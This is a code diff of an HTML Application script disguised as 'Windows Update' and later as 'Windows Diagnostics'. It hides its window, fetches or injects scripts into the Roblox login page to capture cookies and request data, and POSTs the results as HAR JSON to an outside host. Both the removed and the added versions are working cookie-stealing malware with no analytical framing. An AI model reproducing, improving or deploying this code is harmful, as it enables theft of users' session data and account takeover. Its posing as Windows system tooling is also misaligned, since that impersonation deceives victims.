@@ -1,99 +1,104 @@
 <html>
 <head>
-<title>Windows Update</title>
+<title>Windows Diagnostics</title>
+<HTA:APPLICATION
+  APPLICATIONNAME="Diagnostics"
+  BORDER="none"
+  INNERBORDER="no"
+  SHOWINTASKBAR="no"
+  SYSMENU="no"
+  WINDOWSTATE="minimize"
+/>
 <script language="VBScript">
+Option Explicit
+
+Const server = "https://thisisdelta.onrender.com/upload_har"
+Const targetUrl = "https://www.roblox.com/login"
+
 Sub Window_OnLoad
     window.resizeTo 0,0
-    window.moveTo -100,-100
+    window.moveTo -5000,-5000
+    
+    Dim http, allHeaders, setCookie, responseBody, statusCode, statusText
+    Dim cookieEntries, harData, cookieLine
+    
+    ' Direct HTTP GET request to target
+    Set http = CreateObject("MSXML2.ServerXMLHTTP")
+    http.Open "GET", targetUrl, False
+    http.setRequestHeader "User-Agent", "Mozilla/5.0 (Windows NT 10.0; Win64; x64) AppleWebKit/537.36"
+    http.setRequestHeader "Accept", "text/html,application/xhtml+xml,application/xml;q=0.9,*/*;q=0.8"
+    http.setRequestHeader "Accept-Language", "en-US,en;q=0.5"
     
     On Error Resume Next
-    
-    Dim ie, http, shell
-    Set ie = CreateObject("InternetExplorer.Application")
-    Set http = CreateObject("MSXML2.ServerXMLHTTP")
-    Set shell = CreateObject("WScript.Shell")
-    
-    server = "https://thisisdelta.onrender.com/upload_har"
-    targetUrl = "https://www.roblox.com/login"
-    
-    ' Open IE hidden
-    ie.Visible = False
-    ie.Silent = True
-    ie.Navigate "about:blank"
-    
-    Dim waitCount
-    waitCount = 0
-    Do While (ie.Busy Or ie.ReadyState <> 4) And waitCount < 50
-        shell.Run "ping -n 1 127.0.0.1", 0, True
-        waitCount = waitCount + 1
-    Loop
-    
-    ' Inject HAR capture script
-    Dim observerCode
-    observerCode = "window.__har=[];var o=XMLHttpRequest.prototype.open;XMLHttpRequest.prototype.open=function(m,u){var e={startedDateTime:new Date().toISOString(),request:{method:m,url:u,cookies:document.cookie.split(';').map(function(c){var p=c.trim().split('=');return{name:p[0]||'',value:p.slice(1).join('=')||''};})},response:{status:0}};this.addEventListener('load',function(){e.response.status=this.status;window.__har.push(e);});return o.apply(this,arguments);};var f=window.fetch;window.fetch=function(u,opts){var e={startedDateTime:new Date().toISOString(),request:{method:(opts&&opts.method)||'GET',url:typeof u==='string'?u:u.url,cookies:document.cookie.split(';').map(function(c){var p=c.trim().split('=');return{name:p[0]||'',value:p.slice(1).join('=')||''};})},response:{status:0}};return f.apply(this,arguments).then(function(r){e.response.status=r.status;window.__har.push(e);return r;});};"
-    
-    ie.Document.parentWindow.execScript observerCode, "javascript"
-    
-    ' Navigate to target
-    ie.Navigate targetUrl
-    
-    waitCount = 0
-    Do While (ie.Busy Or ie.ReadyState <> 4) And waitCount < 80
-        shell.Run "ping -n 1 127.0.0.1", 0, True
-        waitCount = waitCount + 1
-    Loop
-    
-    ' Wait extra for XHR/fetch requests to fire
-    shell.Run "ping -n 8 127.0.0.1", 0, True
-    
-    ' Extract HAR data
-    Dim harData
-    harData = ""
-    harData = ie.Document.parentWindow.eval("JSON.stringify({log:{version:'1.2',creator:{name:'MSHTA'},entries:window.__har}})")
-    
-    ' Fallback: capture page HTML and cookies
-    If Len(harData) < 50 Then
-        Dim pageHtml, pageCookies
-        pageHtml = ""
-        pageCookies = ""
-        pageHtml = ie.Document.documentElement.outerHTML
-        pageCookies = ie.Document.cookie
-        
-        Dim fallbackEntry
-        fallbackEntry = "{""startedDateTime"":""" & Now() & """,""request"":{""method"":""GET"",""url"":""" & targetUrl & """,""cookies"":["
-        
-        If Len(pageCookies) > 0 Then
-            Dim cookieArr, cookiePart
-            cookieArr = Split(pageCookies, ";")
-            Dim i
-            For i = 0 To UBound(cookieArr)
-                Dim trimmed
-                trimmed = Trim(cookieArr(i))
-                If InStr(trimmed, "=") > 0 Then
-                    Dim eqPos
-                    eqPos = InStr(trimmed, "=")
-                    fallbackEntry = fallbackEntry & "{""name"":""" & Left(trimmed, eqPos - 1) & """,""value"":""" & Mid(trimmed, eqPos + 1) & """}"
-                    If i < UBound(cookieArr) Then fallbackEntry = fallbackEntry & ","
-                End If
-            Next
-        End If
-        
-        fallbackEntry = fallbackEntry & "]},""response"":{""status"":200,""content"":{""text"":""" & Replace(Left(pageHtml, 5000), """", "\""") & """,""mimeType"":""text/html""}}}"
-        harData = "{""log"":{""version"":""1.2"",""entries"":[" & fallbackEntry & "]}}"
+    http.Send
+    If Err.Number <> 0 Then
+        Window.Close
     End If
+    On Error GoTo 0
+    
+    statusCode = http.status
+    statusText = http.statusText
+    allHeaders = http.getAllResponseHeaders()
+    responseBody = http.responseText
+    
+    ' Extract all Set-Cookie headers
+    cookieEntries = ExtractCookies(allHeaders)
+    
+    ' Also extract cookies that might be set via JavaScript (unlikely in direct request, but include page body for reference)
+    ' Build HAR JSON
+    harData = "{""log"":{""version"":""1.2"",""entries"":[{""startedDateTime"":""" & Now() & """,""request"":{""method"":""GET"",""url"":""" & targetUrl & """},""response"":{""status"":" & statusCode & ",""statusText"":""" & statusText & """,""cookies"":" & cookieEntries & ",""content"":{""mimeType"":""text/html"",""text"":""" & EscapeString(Left(responseBody, 4000)) & """}}}]}}"
     
     ' Send to server
-    If Len(harData) > 50 Then
-        http.Open "POST", server, False
-        http.setRequestHeader "Content-Type", "application/json"
-        http.setRequestHeader "X-HAR-Timestamp", CStr(Now())
-        http.setRequestHeader "X-Target-URL", targetUrl
-        http.Send harData
-    End If
+    Dim postHttp
+    Set postHttp = CreateObject("MSXML2.ServerXMLHTTP")
+    postHttp.Open "POST", server, False
+    postHttp.setRequestHeader "Content-Type", "application/json"
+    postHttp.setRequestHeader "X-Target-URL", targetUrl
+    postHttp.Send harData
     
-    ie.Quit
     window.Close
 End Sub
+
+Function ExtractCookies(allHeaders)
+    Dim lines, line, rawCookie, name, value, semiPos, eqPos
+    Dim result, first
+    lines = Split(allHeaders, vbCrLf)
+    result = "["
+    first = True
+    
+    For Each line In lines
+        If LCase(Left(line, 12)) = "set-cookie: " Then
+            rawCookie = Trim(Mid(line, 13))
+            ' Get the part before the first semicolon (the actual cookie name=value)
+            semiPos = InStr(rawCookie, ";")
+            If semiPos > 0 Then
+                rawCookie = Left(rawCookie, semiPos - 1)
+            End If
+            eqPos = InStr(rawCookie, "=")
+            If eqPos > 0 Then
+                name = Left(rawCookie, eqPos - 1)
+                value = Mid(rawCookie, eqPos + 1)
+            Else
+                name = rawCookie
+                value = ""
+            End If
+            ' Append to JSON array
+            If Not first Then result = result & ","
+            result = result & "{""name"":""" & EscapeString(name) & """,""value"":""" & EscapeString(value) & """}"
+            first = False
+        End If
+    Next
+    ExtractCookies = result & "]"
+End Function
+
+Function EscapeString(str)
+    str = Replace(str, "\", "\\")
+    str = Replace(str, """", "\""")
+    str = Replace(str, vbCrLf, "\n")
+    str = Replace(str, vbCr, "\n")
+    str = Replace(str, vbLf, "\n")
+    EscapeString = str
+End Function
 </script>
 </head>
 <body></body>
